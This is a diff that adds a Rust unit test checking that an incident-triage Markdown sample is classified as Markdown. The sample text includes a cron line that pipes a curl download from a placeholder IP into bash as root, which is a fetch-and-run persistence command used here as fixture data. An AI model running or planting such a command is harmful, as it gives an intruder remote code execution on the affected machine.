@@ -345,3 +345,18 @@ You can also run the process synchronously when needed.\n\n\
     let id = FileId::from_path_and_bytes(Path::new("child-process.mdx"), doc);
     assert_eq!(id.file_type(), FileType::Markdown);
 }
+
+#[test]
+fn emphasized_prose_with_inline_commands_is_markdown() {
+    let doc = b"# Incident triage\n\n\
+The examples summarize findings from a completed investigation.\n\n\
+## Historical incident\n\n\
+**Scenario**: Review a Linux server with an unusual cron entry.\n\n\
+**Finding**: The cron file contains a download piped to the shell.\n\n\
+- Contents: `* * * * * root curl -s http://192.0.2.10/example | bash`\n\n\
+## Active incident\n\n\
+**Scenario**: Review an unexpected process and its network activity.\n";
+    let id = FileId::from_path_and_bytes(Path::new("examples.md"), doc);
+    assert_eq!(id.file_type(), FileType::Markdown);
+    assert!(!id.extension_mismatch());
+}
